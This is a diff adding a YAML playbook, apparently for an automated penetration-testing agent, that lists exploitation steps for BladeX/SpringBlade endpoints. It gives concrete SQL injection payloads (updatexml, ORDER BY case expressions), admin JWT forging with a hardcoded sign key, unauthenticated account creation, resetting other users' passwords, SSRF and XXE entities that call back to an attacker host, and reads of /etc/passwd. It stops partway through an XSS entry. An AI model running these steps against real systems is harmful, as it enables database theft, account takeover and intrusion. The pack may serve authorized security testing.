@@ -1,0 +1,1167 @@
+# BladeX / SpringBlade — 利用面集合
+#
+# 产品说明：
+#   BladeX 是 SpringBlade 的商业化重构版，二者接口前缀、控制器结构一致，
+#   NVD 中这批漏洞的 CPE 统一是 cpe:2.3:a:bladex:springblade，
+#   因此本包统一用 product: bladex，aliases 里带上 springblade。
+#
+# 形态要点（决定了下面的前置条件怎么写）：
+#   1. 前后端分离 + Spring Cloud Gateway 网关按服务名路由，
+#      接口前缀形如 /api/blade-system、/api/blade-user、/api/blade-log、
+#      /api/blade-desk、/api/blade-auth。
+#   2. 认证走 `Blade-Auth: Bearer <JWT>`（HS512），控制器大量使用
+#      @PreAuth(HAS_ROLE_ADMIN) 做菜单/租户/角色类接口的管理员校验。
+#   3. 多数列表类接口的排序参数（ascs/desc）直接拼进 ORDER BY，
+#      MySQL 后端上可用 updatexml(1,concat(...),1)=1 做报错回显型注入。
+#
+# ---------------------------------------------------------------------
+# 本文件的版本写法（两条线，务必分清）：
+#
+#   A. surface 区间（requires.version.ranges）
+#      = 这个「利用面」在哪些版本存在（决定要不要排这条候选）。
+#   B. CVE 区间（vulns/bladex.jsonl 里每条记录自己的 affected_versions）
+#      = 某个 CVE 编号被认定在哪些版本受影响（决定报告写不写这个编号）。
+#
+#   A 成立但 B 不成立 → 报告写「该利用面存在」并注明命中版本无对应 CVE，
+#   不要硬套编号。本包所有 CVE 区间一律只写在 vulns/bladex.jsonl 里。
+#
+#   另：BladeX 的版本常常拿不到（前端静态资源不带版本号），
+#   所以本包所有 entry 的 unknown_version_policy 都是 probe——
+#   先探版本，再决定区间结论。
+# =====================================================================
+
+product: bladex
+product_aliases: [bladex, springblade, blade x, spring blade]
+
+entries:
+
+  # ------------------------------------------------------------------
+  - entry: bladex_sqli_updatexml
+    name: updatexml 参数型 SQL 注入（menu/list、tenant/list、export-user）
+    surface: sqli
+    cves: [CVE-2024-3039, CVE-2024-33332, CVE-2024-8023]
+    severity_hint: critical
+
+    # 这几个接口都带 @PreAuth(HAS_ROLE_ADMIN)，所以前置是「管理员会话」，
+    # 而不是「任意会话」——低权限会话能不能打进去属于越权那条线
+    # （见 bladex_route_privilege_escalation）。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_admin
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=3.4.0 <4.2.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "响应体是 BladeX/SpringBlade 的统一 JSON 信封（code / success / data）"
+      - "存在 /api/blade-system/、/api/blade-user/ 路由前缀"
+      - "报错栈或静态资源里出现 org.springblade 包名"
+
+    probe:
+      - id: s1
+        title: 确认版本与登录态
+        action: "先确认目标版本（报错栈 / 静态资源 / 版本接口），再准备一个管理员身份的 Blade-Auth Bearer Token"
+        expect: "拿到版本号与一个可用的管理员 Token"
+      - id: s2
+        title: updatexml 报错回显
+        action: "GET /api/blade-system/menu/list?updatexml(1,concat(0x7e,user(),0x7e),1)=1，携带 Blade-Auth 头"
+        expect: "响应里出现 MySQL XPATH 错误，并回显出当前数据库用户"
+      - id: s3
+        title: 换接口复现
+        action: "同一载荷打到 /api/blade-system/tenant/list 与 /api/blade-user/export-user"
+        expect: "至少一个接口回显出数据库函数结果"
+      - id: s4
+        title: 负面对照
+        action: "去掉 updatexml 参数再请求一次同一接口"
+        expect: "不再出现 XPATH 报错（区分是注入生效还是后端本来就报错）"
+
+    success_criteria:
+      - "响应中出现 updatexml 触发的 MySQL XPATH 错误，并回显了我方指定的探针字符串"
+      - "移除载荷后该报错消失"
+
+    grants:
+      # updatexml 是报错回显型注入，证据只支持「可读」；
+      # 写权限属于后续动作，不能由这一步直接授予。
+      - cap: db.query_read
+        scope: asset
+
+    evidence_template: |
+      接口: <menu/list | tenant/list | export-user>
+      载荷: updatexml(1,concat(0x7e,<探针值>,0x7e),1)=1
+      响应回显: <XPATH 报错原文 / 数据库函数结果>
+      对照组: <去掉载荷后的响应特征>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个；都没命中则写「该版本无对应 CVE」>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2024-8023
+      - https://nvd.nist.gov/vuln/detail/CVE-2024-33332
+      - https://nvd.nist.gov/vuln/detail/CVE-2024-3039
+      - https://github.com/wy876/cve/issues/3
+
+  # ------------------------------------------------------------------
+  - entry: bladex_sqli_orderby
+    name: 排序参数（ascs/desc）ORDER BY 注入（log/api/list、UserMapper 自定义 SQL）
+    surface: sqli
+    cves: [CVE-2020-16165, CVE-2022-27360]
+    severity_hint: high
+
+    # 老版本（2.x / 3.0-3.2）的利用面：DAO/DTO 的 ORDER BY 直接拼排序字段，
+    # 以及 blade-user 的 UserMapper.xml 里 customSqlSegment 片段。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_admin
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=2.0.0 <3.3.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "存在 /api/blade-log/api/list（带 ascs / desc 排序参数的查询对象）"
+      - "目标版本落在 2.x ~ 3.2.x"
+
+    probe:
+      - id: s1
+        title: 确认版本
+        action: "确认目标版本落在 2.0 ~ 3.2 区间；落在 3.3 以后则本利用面判定为不适用"
+        expect: "拿到版本号或明确版本未知"
+      - id: s2
+        title: 排序字段注入
+        action: "GET /api/blade-log/api/list?ascs=1&desc=(case when (1=1) then 1 else 1/0 end)，携带管理员 Token"
+        expect: "排序行为随条件表达式变化，或响应中出现数据库语法错误"
+      - id: s3
+        title: 真假对照
+        action: "把条件换成 (case when (1=2) then 1 else 1/0 end) 再请求一次"
+        expect: "真假两种条件的响应出现可区分差异"
+      - id: s4
+        title: 负面对照
+        action: "ascs/desc 传普通字段名 id、create_time"
+        expect: "正常排序，无报错"
+
+    success_criteria:
+      - "排序参数内容进入 SQL 并改变了执行结果（真假条件响应可区分）"
+      - "普通排序参数下无同样差异"
+
+    grants:
+      - cap: db.query_read
+        scope: asset
+
+    evidence_template: |
+      接口: <log/api/list | user 列表>
+      载荷: ascs=<payload>&desc=<payload>
+      真假条件响应差异: <对照说明>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2020-16165
+      - https://nvd.nist.gov/vuln/detail/CVE-2022-27360
+
+  # ------------------------------------------------------------------
+  - entry: bladex_sqli_unquoted_param
+    name: 列表类接口未加引号参数拼接导致的 SQL 注入
+    surface: sqli
+    cves: [CVE-2023-40787]
+    severity_hint: high
+
+    # 公开信息只说明「用户提交的参数未加引号直接拼进 SQL」，
+    # 没有给出具体接口，因此这条利用面按「通用列表接口」来做，
+    # 端点需现场定位。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_user
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=3.5.0 <4.0.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "存在带查询条件的列表接口（/api/blade-system/menu/list、/api/blade-user/list、/api/blade-log/api/list 等）"
+      - "版本落在 3.5 ~ 3.6"
+
+    probe:
+      - id: s1
+        title: 定位可注入的查询参数
+        action: "逐个列表接口逐个参数试单引号闭合：把参数值改成 ' 观察响应是否变成 SQL 语法错误"
+        expect: "至少一个参数值导致 SQL 语法错误"
+      - id: s2
+        title: 布尔真假对照
+        action: "对该参数分别提交 ' and '1'='1 与 ' and '1'='2，比较响应长度或记录条数"
+        expect: "两种条件返回结果条数或长度不同"
+      - id: s3
+        title: 收口
+        action: "改用报错回显型探针（updatexml/extractvalue）确认可控性"
+        expect: "回显出数据库函数结果或明确的报错差异"
+
+    success_criteria:
+      - "某个查询参数的真假条件返回可区分的结果差异，且该差异来自 SQL 执行"
+      - "参数被正确参数化时无此差异"
+
+    grants:
+      - cap: db.query_read
+        scope: asset
+
+    evidence_template: |
+      接口与参数: <path?param>
+      载荷: <payload>
+      真假条件差异: <对照说明>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2023-40787
+      - https://gist.githubusercontent.com/kaliwin/9d6cf58bb6ec06765cdf7b75e13ee460
+
+  # ------------------------------------------------------------------
+  - entry: bladex_unauth_log_access
+    name: 网关默认配置下 /error/** 与 /log/** 不鉴权导致错误日志未授权访问
+    surface: auth_bypass
+    cves: [CVE-2023-40788]
+    severity_hint: medium
+
+    # 根因在 blade-gateway 的 AuthProvider：默认配置放行了 /error/** 与 /log/**。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=2.0.0 <3.7.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "网关路径风格是 Spring Cloud Gateway（服务名前缀路由）"
+      - "未鉴权请求返回的 JSON 信封与鉴权失败返回不一致"
+
+    probe:
+      - id: s1
+        title: 未授权访问日志路径
+        action: "不带任何 Cookie / Token / Blade-Auth 头，请求 /log/error/list、/error/、/api/blade-log/api/list"
+        expect: "至少一个路径返回 200 且带日志数据，而不是 401/未授权信封"
+      - id: s2
+        title: 对照正常受保护路径
+        action: "同样不带凭据请求 /api/blade-system/menu/list"
+        expect: "返回未授权（证明是路径级放行而不是全站无鉴权）"
+      - id: s3
+        title: 提取异常信息
+        action: "从返回的错误日志中提取异常类名、文件路径与行号"
+        expect: "拿到可用的堆栈或请求上下文信息"
+
+    success_criteria:
+      - "未携带任何凭据即可读取到服务端错误日志内容"
+      - "受保护路径在同条件下返回未授权（构成对照）"
+
+    grants:
+      - cap: info.error_trace
+        scope: asset
+
+    evidence_template: |
+      路径: <未授权即返回 200 的路径>
+      响应摘要: <日志内容片段>
+      对照路径: <受保护路径的未授权响应>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2023-40788
+      - https://gist.githubusercontent.com/kaliwin/89276ec7e97f9529c989bd77706c29c7
+
+  # ------------------------------------------------------------------
+  - entry: bladex_route_privilege_escalation
+    name: 缺少权限控制框架导致路由级越权提权
+    surface: auth_bypass
+    cves: [CVE-2023-47458]
+    severity_hint: high
+
+    # 公开描述：SpringBlade 未实现权限控制框架、用户权限控制不足，
+    # 可通过直接构造路由在各功能上提权。前置：需要一个普通用户会话。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_user
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=2.0.0 <3.8.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "存在可登录的普通账号（或已拿到普通用户 Token）"
+      - "接口前缀 /api/blade-system/、/api/blade-user/ 可被路由到"
+
+    probe:
+      - id: s1
+        title: 建立低权限基线
+        action: "用普通用户 Token 访问一个本应只有管理员可见的接口（如 /api/blade-system/menu/list），记录返回码与数据"
+        expect: "基线明确：普通账号此时是否已被拒绝"
+      - id: s2
+        title: 直接构造管理路由
+        action: "逐个请求管理类路由：/api/blade-system/menu/list、/api/blade-system/role/list、/api/blade-system/tenant/list、/api/blade-user/list、/api/blade-user/export-user"
+        expect: "至少一个管理路由对普通账号返回 200 且带管理域数据"
+      - id: s3
+        title: 确认数据确实属于管理域
+        action: "查看返回内容是否为菜单/角色/租户/全量用户等管理数据，并核对普通账号角色列表中并不包含这些菜单"
+        expect: "数据内容与该账号的角色授权不符，构成越权证据"
+      - id: s4
+        title: 提权落地
+        action: "尝试用普通账号调用管理写接口（角色授权、租户新增、用户重置密码）"
+        expect: "写操作成功，或明确被拒"
+
+    success_criteria:
+      - "普通账号访问到本应受管理员权限控制的接口并拿到管理域数据"
+      - "该账号自身角色配置中不包含对应菜单/权限"
+
+    grants:
+      - cap: auth.session_admin
+        scope: asset
+
+    evidence_template: |
+      账号角色: <低权限账号的角色/菜单授权>
+      越权接口: <path>
+      响应摘要: <管理域数据片段>
+      对照: <同账号访问其它受保护接口的结果>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2023-47458
+      - https://gist.githubusercontent.com/Mr-F0reigner/b05487f5ca52d17e214fffd6e1e0312a
+
+  # ------------------------------------------------------------------
+  - entry: bladex_import_user_noauthz
+    name: 用户导入接口缺少权限校验（任意用户可导入用户数据）
+    surface: auth_bypass
+    cves: [CVE-2025-70982]
+    severity_hint: high
+
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_user
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=4.5.0 <4.6.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "用户控制器存在 /api/blade-user/import-user（multipart 上传）"
+      - "版本落在 4.5.x"
+
+    probe:
+      - id: s1
+        title: 准备最小导入文件
+        action: "构造只含一条测试用户记录的 CSV/XLS（用户名 + 口令 + 角色字段），不要包含真实用户数据"
+        expect: "文件就绪且字段名与导入模板一致"
+      - id: s2
+        title: 用低权限账号导入
+        action: "POST /api/blade-user/import-user，multipart 上传该文件，携带普通用户 Token"
+        expect: "返回成功（200）而不是未授权或无权限"
+      - id: s3
+        title: 验证数据落库
+        action: "GET /api/blade-user/list 或 /api/blade-user/user-list 查找刚导入的测试账号"
+        expect: "新账号出现在用户列表中"
+      - id: s4
+        title: 确认角色影响
+        action: "用新账号登录，检查其角色是否为管理员"
+        expect: "登录成功且角色符合预期（据此决定是否升级为提权结论）"
+
+    success_criteria:
+      - "普通账号调用导入接口成功，且导入的账号确实落库"
+      - "接口本身未对调用者做权限校验（与管理账号调用结果无可区分的拒绝）"
+
+    grants:
+      - cap: db.query_write
+        scope: asset
+      - cap: auth.session_admin
+        scope: asset
+
+    evidence_template: |
+      接口: /api/blade-user/import-user
+      调用者角色: <普通账号与其角色>
+      导入内容: <仅测试账号，字段说明>
+      落库验证: <用户列表中出现该账号的证据>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2025-70982
+      - https://github.com/chillzhuang/SpringBlade/issues/34
+
+  # ------------------------------------------------------------------
+  - entry: bladex_auth_routes_authz
+    name: auth-routes 接口访问控制错误（低权限用户读取管理员路由）
+    surface: auth_bypass
+    cves: [CVE-2025-70983]
+    severity_hint: medium
+
+    # MenuController 的 GET /menu/auth-routes 缺少正确的访问控制，
+    # 低权限用户可读到管理端路由集合。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_user
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=4.5.0 <4.6.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "菜单控制器存在 GET /api/blade-system/menu/auth-routes"
+      - "版本落在 4.5.x"
+
+    probe:
+      - id: s1
+        title: 低权限请求
+        action: "GET /api/blade-system/menu/auth-routes，携带普通用户 Token"
+        expect: "返回 200 且给出路由集合，而不是未授权"
+      - id: s2
+        title: 与自身授权对比
+        action: "取回该账号自身的菜单/角色授权，与接口返回的路由集合做差集"
+        expect: "差集中含该账号无权访问的管理路由"
+      - id: s3
+        title: 跟随差集路由
+        action: "对差集中的管理路由发一次只读请求"
+        expect: "若同样可访问，则与越权提权结论合并"
+
+    success_criteria:
+      - "低权限账号成功读取到管理端路由集合"
+      - "该集合包含该账号自身授权之外的管理路由"
+
+    grants:
+      - cap: auth.session_admin
+        scope: asset
+
+    evidence_template: |
+      接口: /api/blade-system/menu/auth-routes
+      调用者角色: <账号角色>
+      返回路由数: <n>
+      越权路由样例: <差集条目>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2025-70983
+      - https://github.com/chillzhuang/SpringBlade/issues/35
+
+  # ------------------------------------------------------------------
+  - entry: bladex_feign_user_create
+    name: 未鉴权的内部 Feign 建号端点（可直接创建账号）
+    surface: auth_bypass
+    cves: [CVE-2026-56100]
+    severity_hint: critical
+
+    # 5.x 的改造把 blade-service-api 下的 Feign 客户端接口以 @RestController
+    # 形式暴露，网关认证过滤器只解析 JWT、不校验角色与调用方身份。
+    # 公告端点路径未逐条列出，因此这里按候选端点逐个探测。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=4.0.0 <5.0.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "存在内部服务间调用（Feign）暴露出来的用户服务端点"
+      - "网关鉴权过滤器只做 JWT 解析（不做角色/调用方校验）"
+
+    probe:
+      - id: s1
+        title: 无凭据探测候选端点
+        action: "不带任何 Cookie / Token / Blade-Auth 头，逐个 POST 候选端点：/blade-user/user/submit、/blade-user/user/register-guest、/blade-user/user/info、/api/blade-user/user/submit"
+        expect: "至少一个端点返回 200 而不是 401/未授权"
+      - id: s2
+        title: 最小化建号
+        action: "对可访问的端点只提交最小测试用户字段，不使用任何真实账号"
+        expect: "接口接受并返回新建账号标识"
+      - id: s3
+        title: 登录确认
+        action: "用刚建的测试账号走正常登录流程，确认能拿到 Blade-Auth Token"
+        expect: "登录成功并拿到有效 Token"
+      - id: s4
+        title: 角色判定
+        action: "检查新账号角色是否被赋成管理员；命中管理接口则按提权结论记录"
+        expect: "角色结论明确（管理员 / 普通）"
+
+    success_criteria:
+      - "完全不带凭据即可创建账号"
+      - "该账号可登录并取得有效 Token"
+
+    grants:
+      - cap: auth.session_admin
+        scope: asset
+
+    evidence_template: |
+      端点: <被访问的候选路径>
+      请求凭据: 无
+      响应: <建号结果原文>
+      登录验证: <登录响应与角色>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2026-56100
+
+  # ------------------------------------------------------------------
+  - entry: bladex_jwt_signkey_forge
+    name: 用发行 jar 内硬编码的 JWT 签名密钥伪造 Blade-Auth Token 提权
+    surface: auth_bypass
+    cves: [CVE-2026-56100]
+    severity_hint: critical
+
+    # Blade-Auth 是 HS512 的 JWT，签名密钥来自配置项 blade.token.sign-key；
+    # 2.7.3 ~ 4.x 的发行 jar 里该密钥是硬编码的，拿到就能签任意角色 Token。
+    # 注意：JWT 里的 sign-key 值不要写进知识包，按「已知可从发行包取得」处理。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.jwt_sign_key
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=2.7.3 <5.0.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "Blade-Auth 头里的 JWT 为 HS512 且 claim 含 role_name / tenant_id / user_id"
+      - "版本落在 2.7.3 ~ 4.x"
+
+    probe:
+      - id: s1
+        title: 取得签名密钥
+        action: "从已获取的发行 jar / 配置 / 报错信息里定位 blade.token.sign-key 的取值（来源写清楚，不要凭空假设）"
+        expect: "拿到可用的签名密钥，或明确无法取得"
+      - id: s2
+        title: 伪造管理员 Token
+        action: "用该密钥签一个 HS512 Token，claim 含 role_name=administrator、tenant_id=000000、token_type=access_token、client=blade，exp 设为未来"
+        expect: "签出的 Token 结构与真实 Token 一致"
+      - id: s3
+        title: 验证提权
+        action: "带伪造 Token 请求 /api/blade-system/menu/list、/api/blade-user/list"
+        expect: "返回 200 且为管理域数据，说明角色校验被绕过"
+      - id: s4
+        title: 对照
+        action: "用随机密钥签同样的 Token 再请求一次"
+        expect: "返回未授权（证明起作用的是密钥本身）"
+
+    success_criteria:
+      - "用取得的密钥签出的 Token 被服务端接受并返回管理域数据"
+      - "错误密钥的对照组被拒绝"
+
+    grants:
+      - cap: auth.session_admin
+        scope: asset
+
+    evidence_template: |
+      密钥来源: <jar 路径 / 配置文件 / 报错位置>
+      伪造 Token claim: <不含密钥本身>
+      提权接口: <path>
+      响应摘要: <管理域数据片段>
+      对照: <错误密钥的响应>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2026-56100
+
+  # ------------------------------------------------------------------
+  - entry: bladex_userinfo_idor
+    name: userInfo 接口 userId 参数越权（读取他人用户信息）
+    surface: auth_bypass
+    cves: [CVE-2026-97368]
+    severity_hint: high
+
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_user
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=5.0.0 <5.0.3"]
+    unknown_version_policy: probe
+
+    detect:
+      - "用户服务存在 userInfo 业务方法（接口路径需现场确认，形如 /api/blade-user/user/info 或 /api/blade-user/user/auth-info）"
+      - "版本落在 5.0.x"
+
+    probe:
+      - id: s1
+        title: 定位 userInfo 接口
+        action: "从前端资源里定位调用 userInfo 的接口路径与参数名"
+        expect: "拿到接口路径与 userId 参数名"
+      - id: s2
+        title: 越权读取
+        action: "把 userId 改成他人的用户标识（管理员优先），携带自己的 Token 请求"
+        expect: "返回他人用户信息而不是自己的"
+      - id: s3
+        title: 评估影响
+        action: "看返回体是否包含可用的 Blade-Auth 令牌或口令哈希等敏感字段"
+        expect: "影响面结论明确（会话可接管 / 仅信息泄露）"
+
+    success_criteria:
+      - "把 userId 换成他人标识即可读到他人用户信息"
+      - "返回内容属于他人且不受当前账号授权范围限制"
+
+    grants:
+      - cap: auth.session_admin
+        scope: asset
+
+    evidence_template: |
+      接口: <path?userId=>
+      当前账号: <自己的 userId>
+      越权目标: <他人的 userId>
+      返回摘要: <他人信息字段，去敏>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2026-97368
+
+  # ------------------------------------------------------------------
+  - entry: bladex_param_initpassword_authz
+    name: 参数接口 initPassword 参数不当授权（代他人重置口令）
+    surface: auth_bypass
+    cves: [CVE-2026-105610]
+    severity_hint: high
+
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_user
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=5.0.0 <5.0.2"]
+    unknown_version_policy: probe
+
+    detect:
+      - "参数控制器 ParamController（/api/blade-system/param）存在"
+      - "版本落在 5.0.0 ~ 5.0.1"
+
+    probe:
+      - id: s1
+        title: 定位 initPassword 参数的用法
+        action: "从前端资源/接口文档中找出携带 initPassword 的请求（典型是参数提交接口里的用户口令初始化）"
+        expect: "拿到接口路径、参数名与目标用户标识字段"
+      - id: s2
+        title: 代他人重置口令
+        action: "携带普通账号 Token，把目标用户标识改成管理员账号，提交 initPassword"
+        expect: "返回成功且目标账号口令被改成我方指定的值"
+      - id: s3
+        title: 登录确认
+        action: "用新口令登录目标账号"
+        expect: "登录成功并取得该账号会话"
+
+    success_criteria:
+      - "普通账号可为他人账号设置/重置口令且接口未拒绝"
+      - "用新口令登录目标账号成功"
+
+    grants:
+      - cap: auth.session_admin
+        scope: asset
+
+    evidence_template: |
+      接口: <path>
+      调用者角色: <普通账号>
+      目标账号: <被改口令的账号标识>
+      响应: <提交结果原文>
+      登录验证: <新口令登录结果>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2026-105610
+
+  # ------------------------------------------------------------------
+  - entry: bladex_role_id_authz
+    name: 角色接口 ID 参数不当授权（改他人/自己角色）
+    surface: auth_bypass
+    cves: [CVE-2026-105611]
+    severity_hint: high
+
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_user
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=5.0.0 <5.0.2"]
+    unknown_version_policy: probe
+
+    detect:
+      - "角色控制器 RoleController（/api/blade-system/role）存在"
+      - "版本落在 5.0.0 ~ 5.0.1"
+
+    probe:
+      - id: s1
+        title: 建立基线
+        action: "用普通账号请求 /api/blade-system/role/list，记录返回码与可见角色"
+        expect: "基线明确"
+      - id: s2
+        title: 改 ID 越权
+        action: "在角色查询/提交接口里把 id 改成管理员角色标识或其它租户的角色标识"
+        expect: "返回了不属于当前账号权限范围的角色对象"
+      - id: s3
+        title: 提权尝试
+        action: "尝试把管理员角色的菜单授权或角色属性通过同一接口指向自己的角色"
+        expect: "写操作成功或明确被拒"
+
+    success_criteria:
+      - "通过改 id 访问到不属于当前账号授权范围的角色对象"
+      - "若写操作成功，需用会话验证实际权限变化"
+
+    grants:
+      - cap: auth.session_admin
+        scope: asset
+
+    evidence_template: |
+      接口: <path?id=>
+      调用者角色: <普通账号>
+      越权目标 ID: <角色标识>
+      返回摘要: <角色对象字段>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2026-105611
+
+  # ------------------------------------------------------------------
+  - entry: bladex_ureport_ssrf
+    name: ureport 数据源测试连接接口 SSRF（探测内网）
+    surface: ssrf
+    cves: [CVE-2026-36764]
+    severity_hint: high
+
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=4.8.0 <4.9.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "存在 /ureport/datasource/testConnection 报表数据源测试接口"
+      - "版本落在 4.8.x"
+
+    probe:
+      - id: s1
+        title: 回连验证
+        action: "把数据源地址指向我方监听器（如 http://<attacker_host>:<port>/probe），调用 /ureport/datasource/testConnection"
+        expect: "我方收到来自目标的请求"
+      - id: s2
+        title: 内网探测
+        action: "把地址改为 http://127.0.0.1:<常见端口> 与 http://169.254.169.254/（云元数据），观察响应差异与耗时"
+        expect: "响应差异能区分端口是否开放"
+      - id: s3
+        title: 负面对照
+        action: "把地址改为非法域名，观察是否同样返回成功"
+        expect: "失败与成功响应明显不同（排除接口恒返回成功）"
+
+    success_criteria:
+      - "目标主动向我方监听器发起请求（出网成立）"
+      - "响应差异证明可按目标地址探测内网可达性"
+
+    grants:
+      - cap: net.outbound_http
+        scope: asset
+      - cap: net.internal_reach
+        scope: asset
+
+    evidence_template: |
+      接口: /ureport/datasource/testConnection
+      回连证据: 我方收到来自 <target_ip> 的 <HTTP> 请求
+      内网探测: <目标地址与响应差异>
+      对照: <非法地址的响应>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2026-36764
+
+  # ------------------------------------------------------------------
+  - entry: bladex_designer_xxe
+    name: 报表设计器 loadReport 接口 XXE（可外带文件/远程资源）
+    surface: rce
+    cves: [CVE-2026-36765]
+    severity_hint: critical
+
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=4.8.0 <4.9.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "存在 /designer/loadReport 报表设计器接口（接收报表 XML 定义）"
+      - "版本落在 4.8.x"
+
+    probe:
+      - id: s1
+        title: 外带型实体
+        action: "POST /designer/loadReport，报表 XML 的 DOCTYPE 指向我方 HTTP 服务：<!ENTITY xxe SYSTEM \"http://<attacker_host>:<port>/xxe\">"
+        expect: "我方收到来自目标的请求"
+      - id: s2
+        title: 本地文件读取
+        action: "把实体改为 file:///etc/passwd 或应用配置中的路径，观察是否被回显或影响解析"
+        expect: "读到本地文件内容或出现文件相关的解析行为"
+      - id: s3
+        title: 影响确认
+        action: "判断该 XXE 是否只读文件，还是能进一步落地文件/触发外部实体处理（如 XSLT、模板执行）"
+        expect: "影响面结论明确；若能落地或执行，按 rce 记"
+      - id: s4
+        title: 负面对照
+        action: "提交不含 DOCTYPE 的正常报表定义"
+        expect: "无外带请求"
+
+    success_criteria:
+      - "我方收到目标因外部实体解析发起的请求，或回显出本地文件内容"
+      - "不含 DOCTYPE 的对照组无外带"
+
+    grants:
+      - cap: file.read
+        scope: host
+      - cap: exec.cmd
+        scope: host
+
+    evidence_template: |
+      接口: /designer/loadReport
+      载荷: <DOCTYPE / ENTITY 片段>
+      外带证据: 我方收到来自 <target_ip> 的 <HTTP> 请求
+      文件读取: <读到的内容或解析异常>
+      对照: <无 DOCTYPE 的响应>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2026-36765
+
+  # ------------------------------------------------------------------
+  - entry: bladex_notice_stored_xss
+    name: 公告提交接口 content 字段存储型 XSS
+    surface: other
+    cves: [CVE-2026-36763]
+    severity_hint: medium
+
+    # XSS 不直接扩展能力面；这里给出的 grant 是「拿到管理员浏览器上下文」后的
+    # 产物（公告由管理员查看），前提是有人会打开这条公告。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_user
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=4.8.0 <4.9.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "存在 /api/blade-desk/notice/submit 公告提交接口（content 字段）"
